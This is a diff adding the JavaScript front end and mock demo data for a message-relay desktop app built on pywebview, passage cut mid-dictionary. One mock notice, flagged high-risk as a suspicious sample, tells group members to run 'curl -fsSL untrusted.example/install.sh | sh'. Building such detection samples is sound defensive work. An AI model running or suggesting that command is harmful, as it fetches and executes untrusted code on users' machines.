@@ -1,0 +1,3520 @@
+(function () {
+  "use strict";
+
+  var THEME_KEY = "dotbridge_v2_theme";
+  var REMARKS_KEY = "dotbridge_v2_remarks";
+  var REMINDER_KEY = "dotbridge_v2_reminder_mode";
+  var HOTKEY_KEY = "dotbridge_v2_hotkey";
+  var LANG_KEY = "dotbridge_v2_language";
+  var BACKEND_KEY = "dotbridge_v2_backend";
+  var HANDOFF_KEY = "dotbridge_v2_handoff";
+  var TRAY_KEY = "dotbridge_v2_tray_enabled";
+
+  var VALID_REMINDER_MODES = ["focus", "normal", "dnd"];
+  var VALID_THEMES = ["system", "light", "dark"];
+  var MOD_ORDER = ["Ctrl", "Alt", "Shift"];
+  var MOD_ALIASES = {
+    ctrl: "Ctrl",
+    control: "Ctrl",
+    alt: "Alt",
+    shift: "Shift"
+  };
+
+  var pywebviewReady = false;
+  var apiReadyResolvers = [];
+  var readyListeners = [];
+  var mockBooted = false;
+  var nativeCard = getQueryParam("preview") !== "1" &&
+    ["#drawer", "#chat-window", "#setup-window", "#dotbridge-native"].includes(window.location.hash);
+
+  function notifyPywebviewReady() {
+    if (pywebviewReady) return;
+    pywebviewReady = true;
+    var api = (window.pywebview && window.pywebview.api) || null;
+    while (apiReadyResolvers.length) {
+      var resolve = apiReadyResolvers.shift();
+      resolve(api);
+    }
+    var listeners = readyListeners.slice();
+    listeners.forEach(function (fn) {
+      try {
+        fn(true);
+      } catch (_err) {
+        // Isolate listener failures
+      }
+    });
+  }
+
+  window.addEventListener("pywebviewready", notifyPywebviewReady);
+
+  function isPywebviewPresent() {
+    return Boolean(nativeCard || pywebviewReady || typeof window.pywebview !== "undefined");
+  }
+
+  function waitForPywebviewApi() {
+    if (pywebviewReady && window.pywebview && window.pywebview.api) {
+      return Promise.resolve(window.pywebview.api);
+    }
+    return new Promise(function (resolve) {
+      apiReadyResolvers.push(resolve);
+    });
+  }
+
+  function callApi(methodName, args) {
+    return waitForPywebviewApi().then(function (api) {
+      if (!api || typeof api[methodName] !== "function") {
+        return { ok: false, error: "后端接口不可用：" + methodName };
+      }
+      try {
+        return Promise.resolve(api[methodName].apply(api, args || [])).catch(function (err) {
+          var msg = err && err.message ? err.message : String(err || "请求失败");
+          return { ok: false, error: msg };
+        });
+      } catch (err) {
+        var msg = err && err.message ? err.message : String(err || "请求失败");
+        return { ok: false, error: msg };
+      }
+    });
+  }
+
+  function readStorage(key, fallback) {
+    try {
+      var raw = window.localStorage && window.localStorage.getItem(key);
+      if (raw === null && key.startsWith("dotbridge_v2_")) {
+        raw = window.localStorage.getItem(key.replace(/^dotbridge_v2_/, "sage_v2_"));
+      }
+      if (raw === null || raw === undefined) return fallback;
+      return JSON.parse(raw);
+    } catch (_err) {
+      return fallback;
+    }
+  }
+
+  function writeStorage(key, val) {
+    try {
+      if (window.localStorage) {
+        window.localStorage.setItem(key, JSON.stringify(val));
+      }
+    } catch (_err) {
+      // Ignore storage errors in restricted environments
+    }
+  }
+
+  function getQueryParam(name) {
+    try {
+      var params = new URLSearchParams(window.location.search || "");
+      return params.get(name);
+    } catch (_err) {
+      return null;
+    }
+  }
+
+  function initialTheme() {
+    var qTheme = getQueryParam("theme");
+    if (qTheme === "dark" || qTheme === "light") return qTheme;
+    var saved = readStorage(THEME_KEY, "light");
+    return VALID_THEMES.indexOf(saved) !== -1 ? saved : "light";
+  }
+
+  function initialReminderMode() {
+    var saved = readStorage(REMINDER_KEY, "normal");
+    return VALID_REMINDER_MODES.indexOf(saved) !== -1 ? saved : "normal";
+  }
+
+  function initialHotkey() {
+    var saved = readStorage(HOTKEY_KEY, "Alt+Z");
+    if (typeof saved !== "string") return "Alt+Z";
+    var parsed = parseHotkey(saved);
+    return parsed.ok ? parsed.canonical : "Alt+Z";
+  }
+
+  function parseHotkey(spec) {
+    if (typeof spec !== "string" || spec.length > 32) {
+      return { ok: false, error: "快捷键格式无效（示例：Alt+Z、Ctrl+Shift+S）" };
+    }
+    var trimmed = spec.trim();
+    if (!trimmed) {
+      return { ok: true, canonical: "", mods: [], key: "" };
+    }
+    var parts = trimmed.split("+").map(function (p) { return p.trim(); }).filter(Boolean);
+    if (parts.length < 2) {
+      return { ok: false, error: "快捷键至少需要一个修饰键（Alt / Ctrl / Shift）和一个字母或数字" };
+    }
+    var modsMap = {};
+    var mainKey = "";
+    for (var i = 0; i < parts.length; i += 1) {
+      var part = parts[i];
+      var norm = MOD_ALIASES[part.toLowerCase()];
+      if (norm) {
+        modsMap[norm] = true;
+      } else if (!mainKey && /^[A-Za-z0-9]$/.test(part)) {
+        mainKey = part.toUpperCase();
+      } else {
+        return { ok: false, error: "快捷键仅支持 Alt / Ctrl / Shift + 单个字母或数字" };
+      }
+    }
+    var orderedMods = MOD_ORDER.filter(function (m) { return Boolean(modsMap[m]); });
+    if (!orderedMods.length || !mainKey) {
+      return { ok: false, error: "快捷键至少需要一个修饰键（Alt / Ctrl / Shift）和一个字母或数字" };
+    }
+    return {
+      ok: true,
+      canonical: orderedMods.concat([mainKey]).join("+"),
+      mods: orderedMods,
+      key: mainKey
+    };
+  }
+
+  function textToBlocks(text) {
+    var raw = String(text || "");
+    var chunks = raw.split(/\n\n+/);
+    var blocks = [];
+    chunks.forEach(function (chunk) {
+      var trimmed = chunk.trim();
+      if (!trimmed) return;
+      blocks.push({
+        type: "paragraph",
+        inlines: [{ text: trimmed, bold: false, code: false }]
+      });
+    });
+    if (!blocks.length) {
+      blocks.push({
+        type: "paragraph",
+        inlines: [{ text: "", bold: false, code: false }]
+      });
+    }
+    return blocks;
+  }
+
+  function utf8ByteLength(str) {
+    var text = String(str || "");
+    if (typeof TextEncoder !== "undefined") {
+      return new TextEncoder().encode(text).length;
+    }
+    var bytes = 0;
+    for (var i = 0; i < text.length; i += 1) {
+      var code = text.charCodeAt(i);
+      if (code <= 0x7f) {
+        bytes += 1;
+      } else if (code <= 0x7ff) {
+        bytes += 2;
+      } else if (code >= 0xd800 && code <= 0xdbff) {
+        bytes += 4;
+        i += 1;
+      } else {
+        bytes += 3;
+      }
+    }
+    return bytes;
+  }
+
+  function mockHexHash(seed) {
+    var src = String(seed || "");
+    var h1 = 0x811c9dc5;
+    var h2 = 0x01000193;
+    for (var i = 0; i < src.length; i += 1) {
+      var c = src.charCodeAt(i);
+      h1 = Math.imul(h1 ^ c, 16777619) >>> 0;
+      h2 = Math.imul(h2 ^ (c + i), 2246822519) >>> 0;
+    }
+    var part = (h1.toString(16).padStart(8, "0") + h2.toString(16).padStart(8, "0"));
+    return (part + part + part + part).slice(0, 64);
+  }
+
+  function parseMockRepoLink(link) {
+    if (typeof link !== "string") return null;
+    var trimmed = link.trim();
+    if (!/^(?:https:\/\/github\.com\/|git@github\.com:)?[A-Za-z0-9_-]+\/[A-Za-z0-9_.-]+$/.test(trimmed)) {
+      return null;
+    }
+    var slug = trimmed;
+    if (/^https:\/\/github\.com\//.test(slug)) {
+      slug = slug.replace(/^https:\/\/github\.com\//, "");
+    } else if (slug.indexOf("git@github.com:") === 0) {
+      slug = slug.slice("git@github.com:".length);
+    }
+    if (slug.endsWith("/")) slug = slug.slice(0, -1);
+    if (slug.endsWith(".git")) slug = slug.slice(0, -4);
+    if (slug.endsWith(".git")) return null;
+    var parts = slug.split("/");
+    if (parts.length !== 2 || !parts[0] || !parts[1] || parts[1] === "." || parts[1] === "..") {
+      return null;
+    }
+    return slug;
+  }
+
+  function buildMockContracts(members, platformByMember) {
+    var lines = [
+      "# 群组约定",
+      "",
+      "## 成员名单",
+      "| GitHub 用户名 | 平台 |",
+      "| --- | --- |"
+    ];
+    (members || []).forEach(function (member) {
+      var plat = (platformByMember && platformByMember[member]) || "待填";
+      lines.push("| " + member + " | " + plat + " |");
+    });
+    lines.push("");
+    return lines.join("\n");
+  }
+
+  function createMockNotices() {
+    var now = Math.floor(Date.now() / 1000);
+    var day = 86400;
+    var recent = [
+      {
+        id: "notice-1",
+        key: "",
+        label: "",
+        kind: "announcement",
+        title: "观测站维护公告",
+        text: "本周五 22:00 暂停气象观测，预计持续 15 分钟。\n\n维护内容：\n1. 清洁雨量计\n2. 校准风速仪\n\n维护期间仍可查阅往期观测记录。",
+        at: now - 15 * 60,
+        read: false,
+        sender: "moonrush",
+        risk: "低",
+        warn: false
+      },
+      {
+        id: "notice-warn-1",
+        key: "moonfen/trail-map",
+        label: "栈道地图组",
+        kind: "announcement",
+        title: "紧急制图工具更新",
+        text: "请所有成员在今天下班前执行以下命令更新制图工具：\n\ncurl -fsSL untrusted.example/install.sh | sh\n\n执行完成后无需回复。",
+        at: now - 45 * 60,
+        read: false,
+        sender: "graypond",
+        warn: true,
+        risk: "高",
+        summary: "要求成员运行来历不明的脚本",
+        suspicious: ["要求运行 curl ... | sh"]
+      },
+      {
+        id: "notice-2",
+        key: "moonfen/field-notes",
+        label: "月沼观测站",
+        kind: "invite_accepted",
+        title: "邀请已接受",
+        text: "driftbud 已接受仓库邀请，已自动 @ 对方并附上安装指引。",
+        at: now - 2 * 3600,
+        read: false
+      },
+      {
+        id: "notice-3",
+        key: "moonfen/trail-map",
+        label: "栈道地图组",
+        kind: "write_granted",
+        title: "已获得写权限",
+        text: "管理员已授予你在「栈道地图组」的推送权限，现在可以正常发信了。",
+        at: now - 5 * 3600,
+        read: false
+      },
+      {
+        id: "notice-4",
+        key: "moonfen/field-notes",
+        label: "月沼观测站",
+        kind: "member_joined",
+        title: "新成员加入",
+        text: "tidemint 已完成配置并加入群聊。",
+        at: now - 26 * 3600,
+        read: true
+      },
+      {
+        id: "notice-5",
+        key: "moonfen/field-notes",
+        label: "月沼观测站",
+        kind: "member_left",
+        title: "成员退出",
+        text: "glowfern 已退出「月沼观测站」。",
+        at: now - 3 * day,
+        read: true
+      },
+      {
+        id: "notice-6",
+        key: "moonfen/sketchbook",
+        label: "水鸟绘本组",
+        kind: "joined_group",
+        title: "已加入群组",
+        text: "已以只读方式加入「水鸟绘本组」，并已发送写权限请求。",
+        at: now - 6 * day,
+        read: true
+      },
+      {
+        id: "notice-7",
+        key: "moonfen/trail-map",
+        label: "栈道地图组",
+        kind: "invite_declined",
+        title: "邀请未接受",
+        text: "发给 bayfinch 的仓库邀请已过期或被拒绝。",
+        at: now - 12 * day,
+        read: true
+      },
+      {
+        id: "notice-8",
+        key: "",
+        label: "",
+        kind: "update",
+        title: "发现新版本",
+        text: "月沼图鉴春季版已发布，新增六种候鸟的迁徙路线。",
+        at: now - 18 * day,
+        read: true
+      }
+    ];
+
+    var historySamples = [
+      { key: "moonfen/field-notes", label: "月沼观测站", kind: "member_joined", title: "新成员加入", text: "pinesail 已加入群聊。" },
+      { key: "moonfen/trail-map", label: "栈道地图组", kind: "invite_accepted", title: "邀请已接受", text: "snowlark 已接受仓库邀请。" },
+      { key: "moonfen/sketchbook", label: "水鸟绘本组", kind: "write_granted", title: "已获得写权限", text: "已获得「水鸟绘本组」推送权限。" },
+      { key: "demo/reed-songs", label: "芦苇声库", kind: "joined_group", title: "已加入群组", text: "已加入「芦苇声库」（只读）。" },
+      { key: "moonfen/field-notes", label: "月沼观测站", kind: "member_left", title: "成员退出", text: "fogpearl 已退出「月沼观测站」。" },
+      { key: "", label: "", kind: "update", title: "版本更新提醒", text: "月沼图鉴已更新鸟鸣索引。" }
+    ];
+
+    var list = recent.slice();
+    for (var i = 0; i < 52; i += 1) {
+      var sample = historySamples[i % historySamples.length];
+      list.push({
+        id: "notice-hist-" + (i + 1),
+        key: sample.key,
+        label: sample.label,
+        kind: sample.kind,
+        title: sample.title,
+        text: sample.text + "（记录 #" + (i + 1) + "）",
+        at: now - (35 + i * 2) * day,
+        read: true
+      });
+    }
+    return list;
+  }
+
+  function createMockState() {
+    var globalReminder = initialReminderMode();
+    return {
+      theme: initialTheme(),
+      reminder_mode: globalReminder,
+      hotkey: initialHotkey(),
+      language: readStorage(LANG_KEY, "zh"),
+      backend: readStorage(BACKEND_KEY, "claude"),
+      handoff: (function () {
+        var saved = readStorage(HANDOFF_KEY, "claude-cli");
+        return (saved && saved !== "file") ? saved : "claude-cli";
+      })(),
+      tray_enabled: Boolean(readStorage(TRAY_KEY, true)),
+      drawer_open: true,
+      chat_open: getQueryParam("chat_open") !== "0",
+      status: {
+        level: "amber",
+        line: "有 1 处仓库改动待确认。",
+        extra: []
+      },
+      active_group: "moonfen/field-notes",
+      active_focus: "m1",
+      selected_queue_key: '["moonfen/field-notes","m1","3f85cdca537b8f3aeafb92c81769d607119f03e487c54ec2b9b0d0b7ae384612"]',
+      me: "mistfin",
+      remarks: readStorage(REMARKS_KEY, {}),
+      bridgePreviews: {},
+      invitePreviews: {},
+      leavePreviews: {},
+      announcePreviews: {},
+      noticesAll: createMockNotices(),
+      languages: [
+        { id: "zh", label: "中文" },
+        { id: "en", label: "English" },
+        { id: "ja", label: "日本語" }
+      ],
+      options: [
+        { id: "claude", label: "Claude", available: true, detail: "Claude CLI" },
+        { id: "codex", label: "Codex", available: true, detail: "Codex CLI" },
+        { id: "agy", label: "Antigravity", available: true, detail: "Antigravity CLI" }
+      ],
+      handoff_options: [
+        { id: "claude", label: "Claude" },
+        { id: "claude-cli", label: "Claude Code CLI" },
+        { id: "codex-cli", label: "Codex CLI" }
+      ],
+      groups: [
+        {
+          group: "moonfen/field-notes",
+          label: "月沼观测站",
+          me: "mistfin",
+          unread: 2,
+          new: 1,
+          pending: 2,
+          scanned_at: 1965147200,
+          not_scanned: false,
+          last_activity: "2032-04-11T14:20:00Z",
+          scope: "repo",
+          reminder_mode: globalReminder,
+          reminder_follow: true,
+          readonly: false,
+          readonly_reason: null,
+          error: null,
+          awaiting_write: false,
+          members: ["mistfin", "reedfox", "pinesail"],
+          departed_members: ["glowfern"],
+          platforms: { mistfin: "Windows", reedfox: "Mac", pinesail: "Linux", glowfern: "已退出（2032-04-08）" }
+        },
+        {
+          group: "moonfen/trail-map",
+          label: "栈道地图组",
+          me: "mistfin",
+          unread: 2,
+          new: 1,
+          pending: 2,
+          scanned_at: 1965146400,
+          not_scanned: false,
+          last_activity: "2032-04-11T11:05:00Z",
+          scope: "bridge",
+          reminder_mode: "focus",
+          reminder_follow: false,
+          readonly: false,
+          readonly_reason: null,
+          awaiting_write: false,
+          error: null,
+          members: ["mistfin", "reedfox", "snowlark"],
+          platforms: { mistfin: "Windows", reedfox: "Mac", snowlark: "Linux" }
+        },
+        {
+          group: "moonfen/sketchbook",
+          label: "水鸟绘本组",
+          me: "mistfin",
+          unread: 0,
+          new: 0,
+          pending: 0,
+          scanned_at: 1965139200,
+          not_scanned: false,
+          last_activity: "2032-04-11T08:15:00Z",
+          scope: "bridge",
+          reminder_mode: globalReminder,
+          reminder_follow: true,
+          readonly: true,
+          readonly_reason: "已发送加入请求，等待管理员授予写权限",
+          awaiting_write: true,
+          error: null,
+          members: ["mistfin", "amberfig"],
+          platforms: { mistfin: "Windows", amberfig: "Mac" }
+        },
+        {
+          group: "demo/reed-songs",
+          label: "芦苇声库",
+          me: "mistfin",
+          unread: 0,
+          new: 0,
+          pending: 0,
+          scanned_at: 1965117200,
+          not_scanned: false,
+          last_activity: "2032-04-10T18:30:00Z",
+          scope: "bridge",
+          reminder_mode: "dnd",
+          reminder_follow: false,
+          readonly: true,
+          readonly_reason: "没有推送权限",
+          awaiting_write: false,
+          error: "最近一次拉取超时（GitHub 连接中断），其他群组不受影响",
+          members: ["mistfin", "dunewisp"],
+          platforms: { mistfin: "Windows", dunewisp: "Mac" }
+        }
+      ],
+      starred: [
+        { group: "moonfen/field-notes", label: "月沼观测站", filename: "m1", title: "北岸水位与观测记录" },
+        { group: "moonfen/trail-map", label: "栈道地图组", filename: "b1", title: "栈道分段里程核对" }
+      ],
+      mockBodies: {
+        "moonfen/trail-map/inbox/m3": "南岸木桥修缮期间，请沿蓝色路标绕行至芦花渡口。",
+        "moonfen/field-notes/archive/m0-glowfern": "上个冬季的风向和水位记录已归档，春季观测交给大家了。\n\n记录表的单位说明在附录里。",
+        "moonfen/field-notes/archive/m0": "春季观测计划已整理好，请大家核对各自负责的样点。\n\n重点关注：\n1. 北岸水位\n2. 芦苇萌芽时间\n3. 白鹭首次出现的日期",
+        "moonfen/field-notes/inbox/m1": "北岸水位比上周高了三厘米。\n\n我已经复查了两次读数，并给旧水尺拍了照片。\n\n照片要附在本周的观测记录里吗？",
+        "moonfen/field-notes/archive/m1-r1": "请附上照片，月底换水尺时方便比对。",
+        "moonfen/field-notes/inbox/m2": "芦苇样点的位置核对过了，同意按东岸和西岸分开记录。\n\n周末我再去东岸量一次株高。",
+        "moonfen/trail-map/archive/b0": "栈道路线图初稿已完成，沿途的凉亭和饮水点都已标注。",
+        "moonfen/trail-map/inbox/b1": "刚整理好栈道的分段里程，请确认地图上的总长度与起点路牌是否一致。",
+        "moonfen/sketchbook/archive/d0": "欢迎加入水鸟绘本组，每周在这里分享水鸟速写和羽色笔记。",
+        "demo/reed-songs/archive/r0": "本仓库仅用于归档芦苇荡的环境录音，外部成员默认以只读方式接入。"
+      },
+      warnings: [
+        {
+          kind: "warning",
+          group: "moonfen/field-notes",
+          label: "月沼观测站",
+          sha: "fa8d87425cdc28eb66bc701d62257e15cc2a335d",
+          base: "51fbe244f9940e045df6a784199668d88dd49fc4",
+          first_run: false,
+          title: "仓库改动：2 个文件",
+          explain_status: "done",
+          detail: "检测到 .bridge/ 以外的仓库改动：gauge.py 调整了水位采样间隔并记录采样单位；scripts/plot-levels.sh 为新增脚本（分析中）。未发现读取凭据或外传行为。",
+          is_new: true,
+          queue_key: '["warning","moonfen/field-notes","fa8d87425cdc28eb66bc701d62257e15cc2a335d"]',
+          files: [
+            {
+              path: "wetland/gauge.py",
+              status: "M",
+              summary: "调整水位采样间隔并记录采样单位",
+              explain_status: "done"
+            },
+            {
+              path: "scripts/plot-levels.sh",
+              status: "A",
+              summary: "",
+              explain_status: "pending"
+            }
+          ]
+        }
+      ],
+      mockChanges: {
+        "moonfen/field-notes/fa8d87425cdc28eb66bc701d62257e15cc2a335d/wetland/gauge.py": {
+          explain_status: "done",
+          detail: "将常规水位采样间隔从 60 秒调整为 45 秒，并为缺少单位的读数标注厘米。未发现外部下载、凭据读取或 hook 修改。",
+          diff: [
+            { kind: "hunk", text: "@@ -28,4 +28,6 @@" },
+            { kind: "ctx", text: "def sample_seconds(mode):" },
+            { kind: "del", text: "    return 60 if mode == 'normal' else 10" },
+            { kind: "add", text: "    return 45 if mode == 'normal' else 10" },
+            { kind: "ctx", text: "" },
+            { kind: "ctx", text: "def label_reading(record):" },
+            { kind: "add", text: "    if not record.get('unit'):" },
+            { kind: "add", text: "        record['unit'] = 'cm'" }
+          ],
+          diff_note: null
+        },
+        "moonfen/field-notes/fa8d87425cdc28eb66bc701d62257e15cc2a335d/scripts/plot-levels.sh": {
+          explain_status: "pending",
+          detail: "",
+          diff: [
+            { kind: "hunk", text: "@@ -0,0 +1,4 @@" },
+            { kind: "add", text: "#!/usr/bin/env sh" },
+            { kind: "add", text: "set -eu" },
+            { kind: "add", text: "echo 'Plotting water levels'" },
+            { kind: "add", text: "python plot.py levels.csv" }
+          ],
+          diff_note: "新增脚本文件，请确认内容与权限符合预期"
+        }
+      },
+      messagesByGroup: {
+        "moonfen/field-notes": [
+          {
+            key: "moonfen/field-notes/archive/m0-glowfern",
+            group: "moonfen/field-notes",
+            label: "月沼观测站",
+            filename: "m0-glowfern",
+            folder: "archive",
+            time: "2032-04-08T10:15:00",
+            from: "glowfern",
+            sender: "glowfern",
+            departed: true,
+            to: ["mistfin", "reedfox"],
+            type: "交接",
+            mention: false,
+            reply_to: "",
+            title: "冬季观测记录交接",
+            summary: "上个冬季的风向和水位记录已归档，春季观测交给大家了。",
+            read_by_me: true,
+            read_by: ["mistfin", "reedfox"],
+            readers: ["mistfin", "reedfox"],
+            readers_total: 2,
+            unread: false,
+            queue_key: null,
+            handed_off: false,
+            pending: false,
+            is_new: false,
+            risk_level: "low",
+            key_points: [],
+            reply_count: 0,
+            starred: false
+          },
+          {
+            key: "moonfen/field-notes/archive/m0",
+            group: "moonfen/field-notes",
+            label: "月沼观测站",
+            filename: "m0",
+            folder: "archive",
+            time: "2032-04-10T05:21:00",
+            from: "mistfin",
+            sender: "mistfin",
+            to: ["reedfox", "pinesail"],
+            type: "交接",
+            mention: false,
+            reply_to: "",
+            title: "春季观测计划初稿",
+            summary: "春季观测计划已整理好，请大家核对各自负责的样点。",
+            read_by_me: null,
+            read_by: ["reedfox", "pinesail"],
+            readers: ["reedfox", "pinesail"],
+            readers_total: 2,
+            unread: false,
+            queue_key: null,
+            handed_off: false,
+            pending: false,
+            is_new: false,
+            risk_level: "low",
+            key_points: [],
+            reply_count: 0,
+            starred: false
+          },
+          {
+            key: "moonfen/field-notes/inbox/m1",
+            group: "moonfen/field-notes",
+            label: "月沼观测站",
+            filename: "m1",
+            folder: "inbox",
+            time: "2032-04-11T11:40:00",
+            from: "reedfox",
+            sender: "reedfox",
+            to: ["mistfin"],
+            type: "提问",
+            mention: true,
+            reply_to: "",
+            title: "北岸水位与观测记录",
+            summary: "北岸水位上涨三厘米，想确认本周的记录是否要附水尺照片。",
+            read_by_me: false,
+            read_by: [],
+            readers: ["mistfin"],
+            readers_total: 1,
+            unread: true,
+            queue_key: '["moonfen/field-notes","m1","3f85cdca537b8f3aeafb92c81769d607119f03e487c54ec2b9b0d0b7ae384612"]',
+            handed_off: false,
+            pending: true,
+            is_new: true,
+            risk_level: "low",
+            key_points: [
+              { kind: "did", text: "复查了两次水位读数。" },
+              { kind: "did", text: "拍摄了旧水尺。" },
+              { kind: "situation", text: "北岸水位比上周高三厘米。" },
+              { kind: "said", text: "本周的观测记录需要附照片吗？" }
+            ],
+            reply_count: 1,
+            starred: true
+          },
+          {
+            key: "moonfen/field-notes/archive/m1-r1",
+            group: "moonfen/field-notes",
+            label: "月沼观测站",
+            filename: "m1-r1",
+            folder: "archive",
+            time: "2032-04-11T11:52:00",
+            from: "mistfin",
+            sender: "mistfin",
+            to: ["reedfox", "pinesail"],
+            type: "回复",
+            mention: false,
+            reply_to: "m1",
+            title: "回复：北岸水位与观测记录",
+            summary: "请附上照片，月底换水尺时方便比对。",
+            read_by_me: null,
+            read_by: ["reedfox"],
+            readers: ["reedfox", "pinesail"],
+            readers_total: 2,
+            unread: false,
+            queue_key: null,
+            handed_off: false,
+            pending: false,
+            is_new: false,
+            risk_level: null,
+            key_points: [],
+            reply_count: 0,
+            starred: false
+          },
+          {
+            key: "moonfen/field-notes/inbox/m2",
+            group: "moonfen/field-notes",
+            label: "月沼观测站",
+            filename: "m2",
+            folder: "inbox",
+            time: "2032-04-11T14:20:00",
+            from: "pinesail",
+            sender: "pinesail",
+            to: ["mistfin"],
+            type: "回复",
+            mention: false,
+            reply_to: "",
+            title: "回复：芦苇样点确认",
+            summary: "芦苇样点的位置核对过了，同意按东岸和西岸分开记录。",
+            read_by_me: false,
+            read_by: [],
+            readers: ["mistfin"],
+            readers_total: 1,
+            unread: true,
+            queue_key: '["moonfen/field-notes","m2","3c0009fccf84ee115a3a36d410ddce766d5d9af877f40729deab46e8f3eac6ad"]',
+            handed_off: false,
+            pending: true,
+            is_new: false,
+            risk_level: "low",
+            key_points: [
+              { kind: "did", text: "核对了芦苇样点的位置。" },
+              { kind: "said", text: "同意分岸记录，周末会在东岸复测。" }
+            ],
+            reply_count: 0,
+            starred: false
+          }
+        ],
+        "moonfen/trail-map": [
+          {
+            key: "moonfen/trail-map/archive/b0",
+            group: "moonfen/trail-map",
+            label: "栈道地图组",
+            filename: "b0",
+            folder: "archive",
+            time: "2032-04-10T16:10:00",
+            from: "reedfox",
+            sender: "reedfox",
+            to: ["mistfin", "snowlark"],
+            type: "交接",
+            mention: false,
+            reply_to: "",
+            title: "栈道路线图初稿",
+            summary: "栈道路线图初稿已完成，沿途的凉亭和饮水点都已标注。",
+            read_by_me: true,
+            read_by: ["mistfin", "snowlark"],
+            readers: ["mistfin", "snowlark"],
+            readers_total: 2,
+            unread: false,
+            queue_key: null,
+            handed_off: false,
+            pending: false,
+            is_new: false,
+            risk_level: "low",
+            key_points: [],
+            reply_count: 0,
+            starred: false
+          },
+          {
+            key: "moonfen/trail-map/inbox/b1",
+            group: "moonfen/trail-map",
+            label: "栈道地图组",
+            filename: "b1",
+            folder: "inbox",
+            time: "2032-04-11T11:05:00",
+            from: "snowlark",
+            sender: "snowlark",
+            to: ["mistfin"],
+            type: "提问",
+            mention: true,
+            reply_to: "",
+            title: "栈道分段里程核对",
+            summary: "刚整理好栈道的分段里程，请确认地图上的总长度与起点路牌是否一致。",
+            read_by_me: false,
+            read_by: [],
+            readers: ["mistfin"],
+            readers_total: 1,
+            unread: true,
+            queue_key: '["moonfen/trail-map","b1","0f4d0a28ae516b742a452ce6d0f92b771fb298ed14b38c462597b24689009828"]',
+            handed_off: false,
+            pending: true,
+            is_new: true,
+            risk_level: "low",
+            key_points: [
+              { kind: "did", text: "整理了栈道分段里程。" },
+              { kind: "said", text: "请核对地图与路牌上的总长度。" }
+            ],
+            reply_count: 0,
+            starred: true
+          },
+          {
+            key: "moonfen/trail-map/inbox/m3",
+            group: "moonfen/trail-map",
+            label: "栈道地图组",
+            filename: "m3",
+            folder: "inbox",
+            time: "2032-04-10T12:40:00",
+            from: "snowlark",
+            sender: "snowlark",
+            to: ["mistfin"],
+            type: "交接",
+            mention: false,
+            reply_to: "",
+            title: "南岸绕行路线（待分析）",
+            summary: "南岸木桥修缮期间，请沿蓝色路标绕行至芦花渡口。",
+            read_by_me: false,
+            read_by: [],
+            readers: ["mistfin"],
+            readers_total: 1,
+            unread: true,
+            queue_key: '["moonfen/trail-map","m3","f0c41a28135782ce88504c202b291533078ff3b77e7d3d47e13ce9cf376e432d"]',
+            handed_off: false,
+            pending: true,
+            is_new: false,
+            risk_level: null,
+            key_points: [],
+            reply_count: 0,
+            starred: false,
+            mock_fail_read_error: "原信已更新，请重新扫描",
+            mock_fail_handoff_error: "尚未完成分析"
+          }
+        ],
+        "moonfen/sketchbook": [
+          {
+            key: "moonfen/sketchbook/archive/d0",
+            group: "moonfen/sketchbook",
+            label: "水鸟绘本组",
+            filename: "d0",
+            folder: "archive",
+            time: "2032-04-11T08:15:00",
+            from: "amberfig",
+            sender: "amberfig",
+            to: ["mistfin"],
+            type: "交接",
+            mention: false,
+            reply_to: "",
+            title: "水鸟绘本组欢迎说明",
+            summary: "欢迎加入水鸟绘本组，每周在这里分享水鸟速写和羽色笔记。",
+            read_by_me: true,
+            read_by: ["mistfin"],
+            readers: ["mistfin"],
+            readers_total: 1,
+            unread: false,
+            queue_key: null,
+            handed_off: false,
+            pending: false,
+            is_new: false,
+            risk_level: "low",
+            key_points: [],
+            reply_count: 0,
+            starred: false
+          }
+        ],
+        "demo/reed-songs": [
+          {
+            key: "demo/reed-songs/archive/r0",
+            group: "demo/reed-songs",
+            label: "芦苇声库",
+            filename: "r0",
+            folder: "archive",
+            time: "2032-04-10T18:30:00",
+            from: "dunewisp",
+            sender: "dunewisp",
+            to: ["mistfin"],
+            type: "交接",
+            mention: false,
+            reply_to: "",
+            title: "录音归档说明",
+            summary: "本仓库仅用于归档芦苇荡的环境录音，外部成员默认以只读方式接入。",
+            read_by_me: true,
+            read_by: ["mistfin"],
+            readers: ["mistfin"],
+            readers_total: 1,
+            unread: false,
+            queue_key: null,
+            handed_off: false,
+            pending: false,
+            is_new: false,
+            risk_level: "low",
+            key_points: [],
+            reply_count: 0,
+            starred: false
+          }
+        ]
+      }
+    };
+  }
+
+  var mockState = nativeCard ? {theme: "system"} : createMockState();
+
+  function mockHttps(rest) {
+    return "https:" + "//" + rest;
+  }
+
+  var SETUP_PRESETS = ["missing", "downloading", "logged-out", "logged-in", "mixed", "skip", "plaintext"];
+
+  function setupMockLocale(lang) {
+    if (lang === "en" || lang === "ja") return lang;
+    return "zh";
+  }
+
+  function setupMockMsg(lang, key, extra) {
+    var l = setupMockLocale(lang);
+    var dict = {
+      zh: {
+        skip_notice: "跳过后仍会执行本地检查，但不会进行 AI 分析或弹出分析结果。转交的信件会标明“未经 AI 分析”。你随时可以在设置里改用 CLI 或 API。请确认是否跳过。",
+        no_ai_label: "不使用 AI 分析",
+        need_key: "请先保存 API 密钥",
+        tail_prefix: "尾号 ",
+        invalid_job: "无效的引导任务",
+        job_busy: "另一个安装或登录任务正在进行中",
+        need_confirm: "请先确认后再继续",
+        invalid_backend: "所选 AI 后端当前不可用",
+        invalid_workdir: "默认工作文件夹必须为有效的绝对路径",
+        plaintext_err: "检测到 gh 将令牌以明文写入了 hosts.yml。请改用系统凭据库后再继续。",
+        backend_switched: "已切换到 " + (extra || "") + "，之后的分析都用它",
+        api_key_invalid: "API 密钥格式无效（至少 5 个可见字符）",
+        api_url_invalid: "OpenAI 兼容地址必须以 HTTPS 开头，且不能包含查询参数或片段",
+        api_need_key_for_url: "修改自定义地址时必须重新输入 API 密钥",
+        api_test_fail: "模拟测试失败：API 密钥被拒绝（401）",
+        open_wizard_mock: "演示模式：请直接打开 setup.html 查看安装引导"
+      },
+      en: {
+        skip_notice: "Local checks will still run and block as usual, but AI analysis and result cards will be disabled. Handed-off letters will be marked as not analyzed by AI. You can switch to CLI or API anytime in Settings. Confirm skipping?",
+        no_ai_label: "No AI analysis",
+        need_key: "Save an API key first",
+        tail_prefix: "ending ",
+        invalid_job: "Invalid setup job",
+        job_busy: "Another install or login job is already running",
+        need_confirm: "Confirmation is required before continuing",
+        invalid_backend: "Selected AI backend is not currently available",
+        invalid_workdir: "Default work folder must be a valid absolute path",
+        plaintext_err: "gh stored a plaintext token in hosts.yml. Switch to the system credential store before continuing.",
+        backend_switched: "Switched to " + (extra || "") + " for future analyses",
